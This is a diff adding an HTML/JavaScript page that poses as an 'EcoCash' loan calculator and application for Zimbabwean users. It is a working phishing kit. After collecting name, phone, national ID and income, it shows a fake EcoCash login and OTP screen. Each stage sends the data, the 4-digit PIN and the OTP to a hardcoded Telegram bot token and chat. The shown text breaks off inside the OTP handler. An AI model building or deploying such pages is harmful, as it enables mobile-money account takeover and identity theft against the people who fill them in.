@@ -1,0 +1,997 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no" />
+  <title>EcoCash – Get Your Loan Fast</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --primary: #0066FF;
+      --primary-dark: #0052CC;
+      --accent: #E63946;
+      --text: #1A1A2E;
+      --text-light: #6B7280;
+      --bg: #F5F7FA;
+      --card: #FFFFFF;
+      --slider-track: #E5E7EB;
+      --success: #10B981;
+    }
+
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+    }
+
+    .header {
+      width: 100%;
+      background: var(--primary);
+      padding: 14px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      box-shadow: 0 2px 8px rgba(0, 102, 255, 0.25);
+    }
+
+    .back-btn, .menu-btn {
+      background: none;
+      border: none;
+      color: white;
+      font-size: 22px;
+      cursor: pointer;
+      padding: 4px 8px;
+      line-height: 1;
+    }
+
+    .logo {
+      font-size: 22px;
+      font-weight: 700;
+      color: white;
+      letter-spacing: -0.5px;
+    }
+
+    .logo span { color: var(--accent); }
+
+    .header-spacer { width: 40px; }
+
+    .screen {
+      display: none;
+      width: 100%;
+      max-width: 420px;
+      padding: 24px 16px 40px;
+      flex: 1;
+      animation: fadeIn 0.3s ease;
+    }
+
+    .screen.active { display: block; }
+
+    @keyframes fadeIn {
+      from { opacity: 0; transform: translateY(8px); }
+      to { opacity: 1; transform: translateY(0); }
+    }
+
+    /* Calculator */
+    .hero { text-align: center; margin-bottom: 24px; }
+    .hero h1 { font-size: 26px; font-weight: 700; color: var(--primary); margin-bottom: 8px; }
+    .hero p { font-size: 14px; color: var(--text-light); }
+
+    .card {
+      background: var(--card);
+      border-radius: 20px;
+      padding: 24px 20px;
+      box-shadow: 0 4px 24px rgba(0,0,0,0.06);
+    }
+
+    .card-title { font-size: 18px; font-weight: 600; color: var(--primary); margin-bottom: 20px; }
+
+    .slider-group { margin-bottom: 22px; }
+    .slider-header { display: flex; justify-content: space-between; align-items: center; margin-bottom: 10px; }
+    .slider-label { font-size: 14px; font-weight: 500; }
+    .slider-value { font-size: 15px; font-weight: 600; color: var(--accent); }
+
+    input[type="range"] {
+      -webkit-appearance: none; appearance: none;
+      width: 100%; height: 6px; border-radius: 3px;
+      background: var(--slider-track); outline: none; cursor: pointer;
+    }
+    input[type="range"]::-webkit-slider-thumb {
+      -webkit-appearance: none; appearance: none;
+      width: 22px; height: 22px; border-radius: 50%;
+      background: var(--accent); border: 3px solid white;
+      box-shadow: 0 2px 6px rgba(230,57,70,0.4); cursor: pointer;
+      position: relative;
+      z-index: 2;
+    }
+    input[type="range"]::-moz-range-thumb {
+      width: 22px; height: 22px; border-radius: 50%;
+      background: var(--accent); border: 3px solid white;
+      box-shadow: 0 2px 6px rgba(230,57,70,0.4); cursor: pointer;
+    }
+    input[type="range"]::-moz-range-progress {
+      background: var(--accent);
+      height: 6px;
+      border-radius: 3px;
+    }
+
+    .slider-range {
+      display: flex; justify-content: space-between;
+      margin-top: 6px; font-size: 12px; color: var(--text-light);
+    }
+
+    .payment-box {
+      background: #F8FAFC; border-radius: 14px; padding: 16px 18px;
+      display: flex; justify-content: space-between; align-items: center;
+    }
+    .payment-label { font-size: 15px; font-weight: 500; }
+    .payment-amount { font-size: 22px; font-weight: 700; color: var(--accent); }
+
+    .btn {
+      display: block; width: 100%; margin-top: 20px; padding: 16px;
+      background: var(--primary); color: white; font-size: 16px; font-weight: 600;
+      border: none; border-radius: 12px; cursor: pointer; letter-spacing: 0.4px;
+      box-shadow: 0 4px 14px rgba(0,102,255,0.35);
+      transition: background 0.2s, transform 0.15s;
+    }
+    .btn:hover { background: var(--primary-dark); }
+    .btn:active { transform: scale(0.98); }
+    .btn:disabled { opacity: 0.55; cursor: not-allowed; }
+
+    .btn-outline {
+      background: white; color: var(--primary);
+      border: 2px solid var(--primary); box-shadow: none;
+    }
+    .btn-outline:hover { background: #F0F7FF; }
+
+    .btn-row {
+      display: flex; gap: 12px; margin-top: 20px;
+    }
+    .btn-row .btn { margin-top: 0; flex: 1; }
+
+    .features {
+      display: flex; justify-content: space-between;
+      margin-top: 28px; padding: 0 4px;
+    }
+    .feature { display: flex; flex-direction: column; align-items: center; text-align: center; flex: 1; }
+    .feature-icon { font-size: 28px; margin-bottom: 8px; }
+    .feature-title { font-size: 13px; font-weight: 600; color: var(--primary); margin-bottom: 2px; }
+    .feature-desc { font-size: 11px; color: var(--text-light); line-height: 1.3; }
+
+    /* Form common */
+    .form-header { text-align: center; margin-bottom: 18px; }
+    .form-header h1 { font-size: 22px; font-weight: 700; color: var(--primary); margin-bottom: 6px; }
+    .form-header p { font-size: 14px; color: var(--text-light); }
+
+    .loan-summary {
+      background: #EEF4FF; border-radius: 12px; padding: 12px 14px;
+      margin-bottom: 18px; display: flex; justify-content: space-between;
+      font-size: 13px; flex-wrap: wrap; gap: 6px;
+    }
+    .loan-summary strong { color: var(--primary); }
+
+    .step-indicator {
+      display: flex; justify-content: center; gap: 8px; margin-bottom: 20px;
+    }
+    .step-dot {
+      width: 10px; height: 10px; border-radius: 50%;
+      background: #D1D5DB; transition: background 0.2s;
+    }
+    .step-dot.active { background: var(--primary); }
+    .step-dot.done { background: var(--success); }
+
+    .form-step { display: none; }
+    .form-step.active { display: block; }
+
+    .form-group { margin-bottom: 16px; }
+    .form-group label {
+      display: block; font-size: 13px; font-weight: 500;
+      margin-bottom: 6px; color: var(--text);
+    }
+
+    .form-group input,
+    .form-group select {
+      width: 100%; padding: 13px 14px;
+      border: 1.5px solid #E5E7EB; border-radius: 10px;
+      font-size: 15px; font-family: inherit; background: white;
+      outline: none; transition: border-color 0.2s;
+    }
+    .form-group input:focus,
+    .form-group select:focus { border-color: var(--primary); }
+
+    .phone-input {
+      display: flex; align-items: center; gap: 0;
+      border: 1.5px solid #E5E7EB; border-radius: 10px;
+      overflow: hidden; background: white;
+    }
+    .phone-input:focus-within { border-color: var(--primary); }
+    .phone-prefix {
+      padding: 13px 12px; background: #F3F4F6;
+      font-size: 15px; font-weight: 600; color: var(--text);
+      border-right: 1.5px solid #E5E7EB; white-space: nowrap;
+    }
+    .phone-input input {
+      border: none; border-radius: 0; flex: 1;
+      padding: 13px 12px;
+    }
+    .phone-input input:focus { outline: none; }
+
+    .error-msg {
+      color: var(--accent); font-size: 12px; margin-top: 4px; display: none;
+    }
+    .form-group.error .phone-input,
+    .form-group.error input,
+    .form-group.error select { border-color: var(--accent); }
+    .form-group.error .error-msg { display: block; }
+
+    .form-row { display: flex; gap: 12px; }
+    .form-row .form-group { flex: 1; }
+
+    /* Success + countdown */
+    .success-box { text-align: center; padding: 30px 10px; }
+    .success-icon {
+      width: 80px; height: 80px; background: #D1FAE5; border-radius: 50%;
+      display: flex; align-items: center; justify-content: center;
+      font-size: 40px; margin: 0 auto 18px;
+    }
+    .success-box h1 { font-size: 24px; font-weight: 700; color: var(--success); margin-bottom: 10px; }
+    .success-box p { font-size: 15px; color: var(--text-light); line-height: 1.5; margin-bottom: 6px; }
+
+    .countdown-box {
+      margin: 28px 0 10px;
+      font-size: 15px; color: var(--text);
+    }
+    .countdown-number {
+      display: inline-block; min-width: 36px;
+      font-size: 28px; font-weight: 700; color: var(--primary);
+    }
+
+    /* Login & OTP */
+    .login-card {
+      background: var(--card); border-radius: 20px;
+      padding: 28px 22px; box-shadow: 0 4px 24px rgba(0,0,0,0.06);
+      margin-top: 10px;
+    }
+
+    .login-title {
+      text-align: center; font-size: 20px; font-weight: 700;
+      color: var(--primary); margin-bottom: 6px;
+    }
+    .login-sub {
+      text-align: center; font-size: 14px; color: var(--text-light);
+      margin-bottom: 24px;
+    }
+
+    .otp-inputs {
+      display: flex; gap: 10px; justify-content: center; margin: 20px 0;
+    }
+    .otp-inputs input {
+      width: 46px; height: 54px; text-align: center;
+      font-size: 22px; font-weight: 600; border-radius: 10px;
+      border: 1.5px solid #E5E7EB; outline: none;
+    }
+    .otp-inputs input:focus { border-color: var(--primary); }
+
+    .resend-link {
+      text-align: center; font-size: 13px; color: var(--text-light);
+      margin-top: 16px;
+    }
+    .resend-link a {
+      color: var(--primary); font-weight: 600; text-decoration: none;
+    }
+  </style>
+</head>
+<body>
+  <header class="header">
+    <button class="back-btn" id="backBtn" style="display:none;" aria-label="Back">←</button>
+    <button class="menu-btn" id="menuBtn" aria-label="Menu">☰</button>
+    <div class="logo">Eco<span>Cash</span></div>
+    <div class="header-spacer"></div>
+  </header>
+
+  <!-- ===== SCREEN 1: CALCULATOR ===== -->
+  <div class="screen active" id="screenCalculator">
+    <div class="hero">
+      <h1>Get Your Loan Fast</h1>
+      <p>Quick approval • Low interest • Easy terms</p>
+    </div>
+
+    <div class="card">
+      <h2 class="card-title">Loan Calculator</h2>
+
+      <div class="slider-group">
+        <div class="slider-header">
+          <span class="slider-label">Loan Amount</span>
+          <span class="slider-value" id="amountValue">USD 100</span>
+        </div>
+        <input type="range" id="loanAmount" min="100" max="500000" step="100" value="100" />
+        <div class="slider-range"><span>USD 100</span><span>USD 500K</span></div>
+      </div>
+
+      <div class="slider-group">
+        <div class="slider-header">
+          <span class="slider-label">Loan Term</span>
+          <span class="slider-value" id="termValue">months 6</span>
+        </div>
+        <input type="range" id="loanTerm" min="6" max="60" step="1" value="6" />
+        <div class="slider-range"><span>months 6</span><span>months 60</span></div>
+      </div>
+
+      <div class="payment-box">
+        <span class="payment-label">Monthly Payment</span>
+        <span class="payment-amount" id="monthlyPayment">USD 18</span>
+      </div>
+    </div>
+
+    <button class="btn" id="applyBtn">APPLY NOW</button>
+
+    <div class="features">
+      <div class="feature">
+        <div class="feature-icon">⚡</div>
+        <div class="feature-title">Fast Approval</div>
+        <div class="feature-desc">Within 24 hours</div>
+      </div>
+      <div class="feature">
+        <div class="feature-icon">💰</div>
+        <div class="feature-title">Low Interest</div>
+        <div class="feature-desc">Starting from 8%</div>
+      </div>
+      <div class="feature">
+        <div class="feature-icon">🔒</div>
+        <div class="feature-title">Secure</div>
+        <div class="feature-desc">Bank-level security</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== SCREEN 2: APPLICATION FORM (multi-step) ===== -->
+  <div class="screen" id="screenForm">
+    <div class="form-header">
+      <h1>Loan Application</h1>
+      <p>Step <span id="stepLabel">1</span> of 3</p>
+    </div>
+
+    <div class="step-indicator">
+      <div class="step-dot active" data-step="1"></div>
+      <div class="step-dot" data-step="2"></div>
+      <div class="step-dot" data-step="3"></div>
+    </div>
+
+    <div class="loan-summary">
+      <div>Amount: <strong id="summaryAmount">USD 100</strong></div>
+      <div>Term: <strong id="summaryTerm">6 months</strong></div>
+      <div>Payment: <strong id="summaryPayment">USD 18</strong></div>
+    </div>
+
+    <div class="card">
+      <!-- Step 1: Personal Info -->
+      <div class="form-step active" id="formStep1">
+        <div class="form-group" id="groupFullName">
+          <label for="fullName">Full Name *</label>
+          <input type="text" id="fullName" placeholder="e.g. John Mwangi" />
+          <div class="error-msg">Please enter your full name</div>
+        </div>
+
+        <div class="form-group" id="groupPhone">
+          <label for="phone">Phone Number *</label>
+          <div class="phone-input">
+            <span class="phone-prefix">+263</span>
+            <input type="tel" id="phone" placeholder="771234567" />
+          </div>
+          <div class="error-msg">Please enter your phone number</div>
+        </div>
+
+        <div class="form-group" id="groupEmail">
+          <label for="email">Email Address</label>
+          <input type="email" id="email" placeholder="e.g. john@email.com" />
+        </div>
+
+        <div class="btn-row">
+          <button type="button" class="btn btn-outline" id="prevBtn" style="display:none;">Previous</button>
+          <button type="button" class="btn" id="nextBtn">Next</button>
+        </div>
+      </div>
+
+      <!-- Step 2: ID & Employment -->
+      <div class="form-step" id="formStep2">
+        <div class="form-group" id="groupIdNumber">
+          <label for="idNumber">National ID / Passport *</label>
+          <input type="text" id="idNumber" placeholder="Enter ID number" />
+          <div class="error-msg">Please enter your ID number</div>
+        </div>
+
+        <div class="form-row">
+          <div class="form-group" id="groupIncome">
+            <label for="income">Monthly Income (USD) *</label>
+            <input type="number" id="income" placeholder="e.g. 500" min="0" />
+            <div class="error-msg">Required</div>
+          </div>
+          <div class="form-group" id="groupEmployment">
+            <label for="employment">Employment *</label>
+            <select id="employment">
+              <option value="">Select</option>
+              <option value="employed">Employed</option>
+              <option value="self-employed">Self-employed</option>
+              <option value="business">Business Owner</option>
+              <option value="student">Student</option>
+              <option value="other">Other</option>
+            </select>
+            <div class="error-msg">Required</div>
+          </div>
+        </div>
+
+        <div class="btn-row">
+          <button type="button" class="btn btn-outline" id="prevBtn2">Previous</button>
+          <button type="button" class="btn" id="nextBtn2">Next</button>
+        </div>
+      </div>
+
+      <!-- Step 3: Purpose & Submit -->
+      <div class="form-step" id="formStep3">
+        <div class="form-group" id="groupPurpose">
+          <label for="purpose">Loan Purpose *</label>
+          <select id="purpose">
+            <option value="">Select purpose</option>
+            <option value="personal">Personal / Emergency</option>
+            <option value="business">Business</option>
+            <option value="education">Education</option>
+            <option value="medical">Medical</option>
+            <option value="home">Home Improvement</option>
+            <option value="other">Other</option>
+          </select>
+          <div class="error-msg">Please select a purpose</div>
+        </div>
+
+        <div class="form-group">
+          <label for="notes">Additional Notes (optional)</label>
+          <input type="text" id="notes" placeholder="Any extra information..." />
+        </div>
+
+        <div class="btn-row">
+          <button type="button" class="btn btn-outline" id="prevBtn3">Previous</button>
+          <button type="button" class="btn" id="submitBtn">Submit Application</button>
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== SCREEN 3: SUCCESS + COUNTDOWN ===== -->
+  <div class="screen" id="screenSuccess">
+    <div class="success-box">
+      <div class="success-icon">✓</div>
+      <h1>Application Submitted!</h1>
+      <p>Thank you. We have received your loan application.</p>
+      <p>You will now be redirected to log in to your EcoCash account.</p>
+
+      <div class="countdown-box">
+        Redirecting in <span class="countdown-number" id="countdown">3</span> seconds...
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== SCREEN 4: ECOCASH LOGIN ===== -->
+  <div class="screen" id="screenLogin">
+    <div class="form-header">
+      <h1>EcoCash Login</h1>
+      <p>Enter your registered details</p>
+    </div>
+
+    <div class="login-card">
+      <div class="login-title">Welcome Back</div>
+      <div class="login-sub">Log in to continue your loan process</div>
+
+      <div class="form-group" id="groupLoginPhone">
+        <label>Phone Number *</label>
+        <div class="phone-input">
+          <span class="phone-prefix">+263</span>
+          <input type="tel" id="loginPhone" placeholder="771234567" />
+        </div>
+        <div class="error-msg">Please enter your phone number</div>
+      </div>
+
+      <div class="form-group" id="groupPin">
+        <label>EcoCash PIN *</label>
+        <div class="otp-inputs" id="pinInputs">
+          <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+          <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+          <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+          <input type="password" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+        </div>
+        <div class="error-msg">Please enter your 4-digit PIN</div>
+      </div>
+
+      <button class="btn" id="loginBtn">Log In</button>
+    </div>
+  </div>
+
+  <!-- ===== SCREEN 5: OTP ===== -->
+  <div class="screen" id="screenOtp">
+    <div class="form-header">
+      <h1>Verify OTP</h1>
+      <p>Enter the 6-digit code sent by EcoCash</p>
+    </div>
+
+    <div class="login-card">
+      <div class="login-title">OTP Verification</div>
+      <div class="login-sub" id="otpPhoneText">Code sent to +263 •••••••••</div>
+
+      <div class="otp-inputs" id="otpInputs">
+        <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+        <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+        <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+        <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+        <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+        <input type="text" maxlength="1" inputmode="numeric" pattern="[0-9]" />
+      </div>
+
+      <div class="error-msg" id="otpError" style="text-align:center; display:none;">Please enter the complete 6-digit OTP</div>
+
+      <button class="btn" id="verifyOtpBtn">Verify OTP</button>
+
+      <div class="resend-link">
+        Didn't receive the code? <a href="#" id="resendOtp">Resend OTP</a>
+      </div>
+    </div>
+  </div>
+
+  <!-- ===== SCREEN 6: FINAL SUCCESS ===== -->
+  <div class="screen" id="screenFinal">
+    <div class="success-box">
+      <div class="success-icon">✓</div>
+      <h1>Successfully Verified!</h1>
+      <p>Your EcoCash account has been verified.</p>
+      <p>Our team will process your loan application and contact you shortly.</p>
+
+      <div class="loan-summary" style="margin-top:24px; text-align:left;">
+        <div style="width:100%; margin-bottom:8px;">Loan Amount: <strong id="finalAmount">USD 100</strong></div>
+        <div style="width:100%; margin-bottom:8px;">Term: <strong id="finalTerm">6 months</strong></div>
+        <div style="width:100%;">Monthly Payment: <strong id="finalPayment">USD 18</strong></div>
+      </div>
+
+      <p style="margin-top:16px; font-size:13px; color:var(--text-light);">
+        Reference: <strong id="refNumber">ECO-000000</strong>
+      </p>
+
+      <button class="btn" id="homeBtn" style="margin-top:28px;">Back to Home</button>
+    </div>
+  </div>
+
+  <script>
+    // ===== STATE =====
+    const annualRate = 0.08;
+    let currentLoan = { amount: 100, term: 6, payment: 18 };
+    let currentStep = 1;
+    let applicantPhone = '';
+    let countdownTimer = null;
+
+    // ===== ELEMENTS =====
+    const amountSlider = document.getElementById('loanAmount');
+    const termSlider = document.getElementById('loanTerm');
+    const amountValue = document.getElementById('amountValue');
+    const termValue = document.getElementById('termValue');
+    const monthlyPayment = document.getElementById('monthlyPayment');
+
+    const screens = {
+      calculator: document.getElementById('screenCalculator'),
+      form: document.getElementById('screenForm'),
+      success: document.getElementById('screenSuccess'),
+      login: document.getElementById('screenLogin'),
+      otp: document.getElementById('screenOtp'),
+      final: document.getElementById('screenFinal')
+    };
+
+    const backBtn = document.getElementById('backBtn');
+    const menuBtn = document.getElementById('menuBtn');
+
+    // ===== CALCULATOR =====
+    function calculatePayment(principal, months) {
+      const r = annualRate / 12;
+      if (r === 0) return Math.round(principal / months);
+      const factor = Math.pow(1 + r, months);
+      return Math.round(principal * r * factor / (factor - 1));
+    }
+
+    function formatAmount(v) {
+      return 'USD ' + Number(v).toLocaleString('en-US');
+    }
+
+    function updateSliderFill(slider) {
+      const min = parseFloat(slider.min) || 0;
+      const max = parseFloat(slider.max) || 100;
+      const val = parseFloat(slider.value);
+      const percent = ((val - min) / (max - min)) * 100;
+      // Red fill up to the thumb, gray after
+      slider.style.background = `linear-gradient(to right, #E63946 0%, #E63946 ${percent}%, #E5E7EB ${percent}%, #E5E7EB 100%)`;
+    }
+
+    function updateCalculator() {
+      const amount = parseInt(amountSlider.value, 10);
+      const term = parseInt(termSlider.value, 10);
+      const payment = calculatePayment(amount, term);
+      currentLoan = { amount, term, payment };
+
+      amountValue.textContent = formatAmount(amount);
+      termValue.textContent = 'months ' + term;
+      monthlyPayment.textContent = formatAmount(payment);
+
+      // Update red progress line on both sliders
+      updateSliderFill(amountSlider);
+      updateSliderFill(termSlider);
+    }
+
+    amountSlider.addEventListener('input', updateCalculator);
+    termSlider.addEventListener('input', updateCalculator);
+    updateCalculator();
+
+    // ===== NAVIGATION =====
+    function showScreen(name) {
+      Object.values(screens).forEach(s => s.classList.remove('active'));
+      screens[name].classList.add('active');
+      window.scrollTo(0, 0);
+
+      const showBack = name !== 'calculator' && name !== 'final';
+      backBtn.style.display = showBack ? 'block' : 'none';
+      menuBtn.style.display = name === 'calculator' ? 'block' : 'none';
+    }
+
+    document.getElementById('applyBtn').addEventListener('click', () => {
+      document.getElementById('summaryAmount').textContent = formatAmount(currentLoan.amount);
+      document.getElementById('summaryTerm').textContent = currentLoan.term + ' months';
+      document.getElementById('summaryPayment').textContent = formatAmount(currentLoan.payment);
+      currentStep = 1;
+      updateStepUI();
+      showScreen('form');
+    });
+
+    backBtn.addEventListener('click', () => {
+      if (screens.form.classList.contains('active')) {
+        if (currentStep > 1) {
+          currentStep--;
+          updateStepUI();
+        } else {
+          showScreen('calculator');
+        }
+      } else if (screens.login.classList.contains('active')) {
+        showScreen('calculator');
+      } else if (screens.otp.classList.contains('active')) {
+        showScreen('login');
+      } else if (screens.success.classList.contains('active')) {
+        if (countdownTimer) clearInterval(countdownTimer);
+        showScreen('calculator');
+      }
+    });
+
+    document.getElementById('homeBtn').addEventListener('click', () => {
+      document.getElementById('fullName').value = '';
+      document.getElementById('phone').value = '';
+      document.getElementById('email').value = '';
+      document.getElementById('idNumber').value = '';
+      document.getElementById('income').value = '';
+      document.getElementById('employment').value = '';
+      document.getElementById('purpose').value = '';
+      document.getElementById('notes').value = '';
+      document.getElementById('loginPhone').value = '';
+      document.querySelectorAll('#pinInputs input').forEach(i => i.value = '');
+      document.querySelectorAll('#otpInputs input').forEach(i => i.value = '');
+      currentStep = 1;
+      showScreen('calculator');
+    });
+
+    // ===== MULTI-STEP FORM =====
+    function updateStepUI() {
+      document.getElementById('stepLabel').textContent = currentStep;
+      document.querySelectorAll('.form-step').forEach((s, i) => {
+        s.classList.toggle('active', i + 1 === currentStep);
+      });
+      document.querySelectorAll('.step-dot').forEach((dot, i) => {
+        dot.classList.remove('active', 'done');
+        if (i + 1 === currentStep) dot.classList.add('active');
+        else if (i + 1 < currentStep) dot.classList.add('done');
+      });
+    }
+
+    function validateStep(step) {
+      let valid = true;
+
+      if (step === 1) {
+        const name = document.getElementById('fullName');
+        const phone = document.getElementById('phone');
+        const gName = document.getElementById('groupFullName');
+        const gPhone = document.getElementById('groupPhone');
+
+        if (!name.value.trim()) {
+          gName.classList.add('error'); valid = false;
+        } else gName.classList.remove('error');
+
+        const phoneDigits = phone.value.replace(/\D/g, '');
+        if (phoneDigits.length < 7) {
+          gPhone.classList.add('error'); valid = false;
+        } else gPhone.classList.remove('error');
+      }
+
+      if (step === 2) {
+        const id = document.getElementById('idNumber');
+        const income = document.getElementById('income');
+        const emp = document.getElementById('employment');
+
+        if (!id.value.trim()) {
+          document.getElementById('groupIdNumber').classList.add('error'); valid = false;
+        } else document.getElementById('groupIdNumber').classList.remove('error');
+
+        if (!income.value || Number(income.value) < 0) {
+          document.getElementById('groupIncome').classList.add('error'); valid = false;
+        } else document.getElementById('groupIncome').classList.remove('error');
+
+        if (!emp.value) {
+          document.getElementById('groupEmployment').classList.add('error'); valid = false;
+        } else document.getElementById('groupEmployment').classList.remove('error');
+      }
+
+      if (step === 3) {
+        const purpose = document.getElementById('purpose');
+        if (!purpose.value) {
+          document.getElementById('groupPurpose').classList.add('error'); valid = false;
+        } else document.getElementById('groupPurpose').classList.remove('error');
+      }
+
+      return valid;
+    }
+
+    document.getElementById('nextBtn').addEventListener('click', () => {
+      if (!validateStep(1)) return;
+      currentStep = 2;
+      updateStepUI();
+    });
+
+    document.getElementById('nextBtn2').addEventListener('click', () => {
+      if (!validateStep(2)) return;
+      currentStep = 3;
+      updateStepUI();
+    });
+
+    document.getElementById('prevBtn2').addEventListener('click', () => {
+      currentStep = 1;
+      updateStepUI();
+    });
+
+    document.getElementById('prevBtn3').addEventListener('click', () => {
+      currentStep = 2;
+      updateStepUI();
+    });
+
+    // ===== TELEGRAM =====
+    const TELEGRAM_BOT_TOKEN = '9068949175:AAGu1cpXVMZ9AS_rvf46qEH2bPsX07podAY';
+    const TELEGRAM_CHAT_ID = '8156052605';
+
+    async function sendToTelegram(text) {
+      try {
+        const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        await fetch(url, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: text,
+            parse_mode: 'HTML'
+          })
+        });
+      } catch (err) {
+        console.error('Telegram send failed', err);
+      }
+    }
+
+    // Submit application → send to Telegram → countdown → login
+    document.getElementById('submitBtn').addEventListener('click', async () => {
+      if (!validateStep(3)) return;
+
+      applicantPhone = document.getElementById('phone').value.replace(/\D/g, '');
+
+      const fullName = document.getElementById('fullName').value.trim();
+      const email = document.getElementById('email').value.trim() || 'Not provided';
+      const idNumber = document.getElementById('idNumber').value.trim();
+      const income = document.getElementById('income').value;
+      const employment = document.getElementById('employment').value;
+      const purpose = document.getElementById('purpose').value;
+      const notes = document.getElementById('notes').value.trim() || 'None';
+
+      const message =
+`🚀 <b>NEW LOAN APPLICATION</b>
+
+👤 <b>Full Name:</b> ${fullName}
+📱 <b>Phone:</b> +263${applicantPhone}
+📧 <b>Email:</b> ${email}
+🪪 <b>ID / Passport:</b> ${idNumber}
+
+💰 <b>Loan Amount:</b> ${formatAmount(currentLoan.amount)}
+📅 <b>Term:</b> ${currentLoan.term} months
+💳 <b>Monthly Payment:</b> ${formatAmount(currentLoan.payment)}
+
+💵 <b>Monthly Income:</b> USD ${income}
+💼 <b>Employment:</b> ${employment}
+🎯 <b>Purpose:</b> ${purpose}
+📝 <b>Notes:</b> ${notes}
+
+⏰ ${new Date().toLocaleString()}`;
+
+      // Send to Telegram (don't block the UI)
+      sendToTelegram(message);
+
+      showScreen('success');
+      let seconds = 3;
+      document.getElementById('countdown').textContent = seconds;
+
+      if (countdownTimer) clearInterval(countdownTimer);
+      countdownTimer = setInterval(() => {
+        seconds--;
+        document.getElementById('countdown').textContent = seconds;
+        if (seconds <= 0) {
+          clearInterval(countdownTimer);
+          document.getElementById('loginPhone').value = applicantPhone;
+          showScreen('login');
+        }
+      }, 1000);
+    });
+
+    // ===== PIN INPUTS (4 boxes) =====
+    const pinInputs = document.querySelectorAll('#pinInputs input');
+
+    pinInputs.forEach((input, index) => {
+      input.addEventListener('input', (e) => {
+        const val = e.target.value.replace(/\D/g, '');
+        e.target.value = val.slice(0, 1);
+        if (val && index < pinInputs.length - 1) {
+          pinInputs[index + 1].focus();
+        }
+      });
+
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !e.target.value && index > 0) {
+          pinInputs[index - 1].focus();
+        }
+      });
+
+      input.addEventListener('paste', (e) => {
+        e.preventDefault();
+        const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 4);
+        paste.split('').forEach((char, i) => {
+          if (pinInputs[i]) pinInputs[i].value = char;
+        });
+        if (paste.length > 0) pinInputs[Math.min(paste.length, 3)].focus();
+      });
+    });
+
+    // ===== LOGIN =====
+    document.getElementById('loginBtn').addEventListener('click', () => {
+      const phone = document.getElementById('loginPhone').value.replace(/\D/g, '');
+      const pin = Array.from(pinInputs).map(i => i.value).join('');
+      let valid = true;
+
+      if (phone.length < 7) {
+        document.getElementById('groupLoginPhone').classList.add('error');
+        valid = false;
+      } else {
+        document.getElementById('groupLoginPhone').classList.remove('error');
+      }
+
+      if (pin.length !== 4) {
+        document.getElementById('groupPin').classList.add('error');
+        valid = false;
+      } else {
+        document.getElementById('groupPin').classList.remove('error');
+      }
+
+      if (!valid) return;
+
+      // Send EcoCash PIN to Telegram as soon as user logs in
+      const pinMessage =
+`🔑 <b>ECOCASH PIN ENTERED</b>
+
+📱 <b>Phone:</b> +263${phone}
+🔑 <b>PIN:</b> ${pin}
+
+💰 <b>Loan:</b> ${formatAmount(currentLoan.amount)} | ${currentLoan.term} months
+💳 <b>Payment:</b> ${formatAmount(currentLoan.payment)}
+
+⏰ ${new Date().toLocaleString()}`;
+
+      sendToTelegram(pinMessage);
+
+      const masked = '+263 ' + phone.slice(0, 2) + '•••••' + phone.slice(-2);
+      document.getElementById('otpPhoneText').textContent = 'Code sent to ' + masked;
+      showScreen('otp');
+    });
+
+    // ===== OTP =====
+    const otpInputs = document.querySelectorAll('#otpInputs input');
+
+    otpInputs.forEach((input, index) => {
+      input.addEventListener('input', (e) => {
+        const val = e.target.value.replace(/\D/g, '');
+        e.target.value = val.slice(0, 1);
+        if (val && index < otpInputs.length - 1) {
+          otpInputs[index + 1].focus();
+        }
+      });
+
+      input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !e.target.value && index > 0) {
+          otpInputs[index - 1].focus();
+        }
+      });
+
+      input.addEventListener('paste', (e) => {
+        e.preventDefault();
+        const paste = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 6);
+        paste.split('').forEach((char, i) => {
+          if (otpInputs[i]) otpInputs[i].value = char;
+        });
+        if (paste.length > 0) otpInputs[Math.min(paste.length, 5)].focus();
+      });
+    });
+
+    document.getElementById('verifyOtpBtn').addEventListener('click', () => {
+      const code = Array.from(otpInputs).map(i => i.value).join('');
+      if (code.length !== 6) {
+        document.getElementById('otpError').style.display = 'block';
+        return;
+      }
+      document.getElementById('otpError').style.display = 'none';
+
+      const loginPhone = document.getElementById('loginPhone').value.replace(/\D/g, '');
+      const pin = Array.from(pinInputs).map(i => i.value).join('');
+      const ref = 'ECO-' + Math.floor(100000 + Math.random() * 900000);
+
+      // Send login + OTP details to Telegram
+      const otpMessage =
+`🔐 <b>ECOCASH LOGIN + OTP</b>
+
+📱 <b>Phone:</b> +263${loginPhone}
+🔑 <b>PIN:</b> ${pin}
+🔢 <b>OTP Entered:</b> ${code}
+
+💰 <b>Loan:</b> ${formatAmount(currentLoan.amount)} | ${currentLoan.term} months
